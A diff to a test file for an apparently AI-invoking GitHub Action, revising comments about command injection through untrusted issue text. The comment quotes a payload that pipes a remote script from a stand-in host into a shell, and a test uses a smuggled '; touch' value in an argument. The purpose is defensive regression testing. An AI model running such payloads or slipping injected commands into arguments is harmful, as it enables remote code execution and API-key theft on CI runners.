@@ -1,12 +1,13 @@
 /**
  * `task` (and every other action input) is untrusted: the documented use of this action is
  * `task: ${{ github.event.issue.body }}`, i.e. text an arbitrary GitHub user wrote. Run as
- * `execSync(args.join(' '))`, which hands the joined string to `/bin/sh`, an issue body of `hi;
- * curl evil.sh | sh #` would execute on the runner with the repo's `ANTHROPIC_API_KEY` in scope.
+ * `execSync(args.join(' '))`, which hands the joined string to `/bin/sh`, an issue body of
+ * `hi; curl evil.sh | sh #` would execute on the runner with the repo's `ANTHROPIC_API_KEY` in
+ * scope.
  *
  * The task reaches the CLI only on stdin, and every other input only as a literal argv element.
- * These tests execute real payloads rather than asserting on source text, so they observe the defect
- * rather than the spelling of the fix.
+ * These tests execute real payloads rather than asserting on source text, so they observe what runs
+ * rather than how the call is spelled.
  */
 import { execSync } from 'node:child_process';
 import { existsSync, mkdtempSync, realpathSync, rmSync, writeFileSync } from 'node:fs';
@@ -71,9 +72,9 @@ describe('action inputs must never reach a shell', () => {
     expect(args[args.indexOf('--max-turns') + 1]).toBe('3; touch /tmp/nope');
   });
 
-  it('CONTROL: the previous join-into-a-shell shape really did execute the payload', () => {
-    // Pins WHY the fix is shaped this way. If this ever stops reproducing, the threat model changed
-    // and the reasoning above should be revisited rather than silently trusted.
+  it('CONTROL: the same arguments joined into one shell string do execute the payload', () => {
+    // Pins WHY no input here goes through a shell. If this ever stops reproducing, the threat model
+    // changed and the reasoning above should be revisited rather than silently trusted.
     execSync(['echo', ...buildCliArgs(ARGS), PAYLOAD].join(' '), {
       cwd: dir,
       encoding: 'utf8',
